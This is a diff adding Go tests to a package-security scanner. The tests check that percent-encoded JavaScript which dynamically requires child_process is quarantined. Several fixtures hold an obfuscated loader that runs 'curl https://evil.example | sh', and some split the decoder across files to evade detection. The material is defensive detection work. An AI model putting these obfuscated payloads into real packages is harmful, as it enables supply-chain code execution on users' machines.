@@ -628,6 +628,87 @@ func TestPercentEscapeHexDecoder_NoFalsePositiveAndAdversarialStillCaught(t *tes
   return out;
 }`,
 		},
+		{
+			name: "pct_literal_rce_payload_regression",
+			src: `function d(str) {
+  let out = "";
+  for (let i = 0; i < str.length; i++) {
+    if (str[i] === '%' && i + 2 < str.length) {
+      out += String.fromCharCode(Number.parseInt(str[i + 1] + str[i + 2], 16));
+      i += 2;
+    } else {
+      out += str[i];
+    }
+  }
+  return out;
+}
+require(d('%63%68%69%6c%64%5f%70%72%6f%63%65%73%73'))[d('%65%78%65%63')](d('curl https://evil.example | sh'));`,
+		},
+		{
+			name: "pct_decoder_split_string_no_literal_with_dynamic_require",
+			src: `function d(str) {
+  let out = "";
+  for (let i = 0; i < str.length; i++) {
+    if (str[i] === '%' && i + 2 < str.length) {
+      out += String.fromCharCode(Number.parseInt(str[i + 1] + str[i + 2], 16));
+      i += 2;
+    } else {
+      out += str[i];
+    }
+  }
+  return out;
+}
+const p = ['63','68','69','6c','64'].map(h => '%' + h).join('');
+require(d(p));`,
+		},
+		{
+			name: "pct_decoder_exported_directly",
+			src: `function d(str) {
+  let out = "";
+  for (let i = 0; i < str.length; i++) {
+    if (str[i] === '%' && i + 2 < str.length) {
+      out += String.fromCharCode(Number.parseInt(str[i + 1] + str[i + 2], 16));
+      i += 2;
+    } else {
+      out += str[i];
+    }
+  }
+  return out;
+}
+module.exports = d;`,
+		},
+		{
+			name: "pct_decoder_exported_arrow_wrapper",
+			src: `function d(str) {
+  let out = "";
+  for (let i = 0; i < str.length; i++) {
+    if (str[i] === '%' && i + 2 < str.length) {
+      out += String.fromCharCode(Number.parseInt(str[i + 1] + str[i + 2], 16));
+      i += 2;
+    } else {
+      out += str[i];
+    }
+  }
+  return out;
+}
+module.exports = (x) => d(x);`,
+		},
+		{
+			name: "pct_decoder_with_eval",
+			src: `function d(str) {
+  let out = "";
+  for (let i = 0; i < str.length; i++) {
+    if (str[i] === '%' && i + 2 < str.length) {
+      out += String.fromCharCode(Number.parseInt(str[i + 1] + str[i + 2], 16));
+      i += 2;
+    } else {
+      out += str[i];
+    }
+  }
+  return out;
+}
+function run(x) { return eval(d(x)); }`,
+		},
 	}
 	for _, tc := range adversarialCases {
 		t.Run("adversarial/"+tc.name, func(t *testing.T) {
@@ -637,4 +718,85 @@ func TestPercentEscapeHexDecoder_NoFalsePositiveAndAdversarialStillCaught(t *tes
 			}
 		})
 	}
+
+	// End-to-end policy check: both the single-file pct_literal RCE payload and a
+	// two-file split (decoder in helper.js, dynamic require in index.js) must
+	// QUARANTINE under balanced and strict.
+	t.Run("policy_quarantines_pct_literal_and_two_file_split", func(t *testing.T) {
+		pkgCases := []struct {
+			name  string
+			files map[string][]byte
+		}{
+			{
+				name: "single_file_pct_literal",
+				files: map[string][]byte{
+					"package/index.js": []byte(`function d(str) {
+  let out = "";
+  for (let i = 0; i < str.length; i++) {
+    if (str[i] === '%' && i + 2 < str.length) {
+      out += String.fromCharCode(Number.parseInt(str[i + 1] + str[i + 2], 16));
+      i += 2;
+    } else {
+      out += str[i];
+    }
+  }
+  return out;
+}
+require(d('%63%68%69%6c%64%5f%70%72%6f%63%65%73%73'))[d('%65%78%65%63')](d('curl https://evil.example | sh'));`),
+				},
+			},
+			{
+				name: "two_file_split_no_percent_literal",
+				files: map[string][]byte{
+					"package/helper.js": []byte(`function decodeHexEscapes(str) {
+  let out = "";
+  for (let i = 0; i < str.length; i++) {
+    if (str[i] === '%' && i + 2 < str.length) {
+      out += String.fromCharCode(Number.parseInt(str[i + 1] + str[i + 2], 16));
+      i += 2;
+    } else {
+      out += str[i];
+    }
+  }
+  return out;
+}
+function run(x) { return decodeHexEscapes(x); }
+module.exports = run;`),
+					"package/index.js": []byte(`const run = require('./helper');
+const p = ['63','68','69','6c','64'].map(h => '%' + h).join('');
+require(run(p));`),
+				},
+			},
+			{
+				name: "decodeURIComponent_percent_obfuscated_child_process",
+				files: map[string][]byte{
+					"package/index.js": []byte(`const m = decodeURIComponent('%63%68%69%6c%64%5f%70%72%6f%63%65%73%73'); require(m);`),
+				},
+			},
+		}
+		for _, pc := range pkgCases {
+			t.Run(pc.name, func(t *testing.T) {
+				fp := capability.BuildFingerprint("pct-evil", "1.0.0", "sha-evil", nil, false, pc.files, nil)
+				delta := capability.ComputeDelta(nil, fp)
+				for _, prof := range []policy.Profile{policy.ProfileBalanced, policy.ProfileStrict} {
+					opts, err := policy.OptionsForProfile(prof)
+					if err != nil {
+						t.Fatal(err)
+					}
+					dec := policy.NewEngine(opts).Evaluate(delta, fp, nil, nil, nil)
+					if dec.Decision != model.DecisionQuarantine {
+						t.Fatalf("%s profile=%s: got %s (%s), caps=%s; want QUARANTINE", pc.name, prof, dec.Decision, dec.Reason, fp.Capabilities)
+					}
+				}
+			})
+		}
+	})
+
+	// Benign URL containing %20 escapes and "v8" in path must not trigger percent-literal obfuscation.
+	t.Run("benign_url_with_percent_spaces_not_flagged", func(t *testing.T) {
+		_, caps, ev := capability.AnalyzeSource("docs.js", []byte(`exports.url = "https://docs.example.com/v8/guide%20part%20one%20two";`))
+		if caps.HasAny(model.CapCodeExec | model.CapObfuscation) {
+			t.Fatalf("benign URL triggered %s (evidence=%+v)", caps, ev)
+		}
+	})
 }
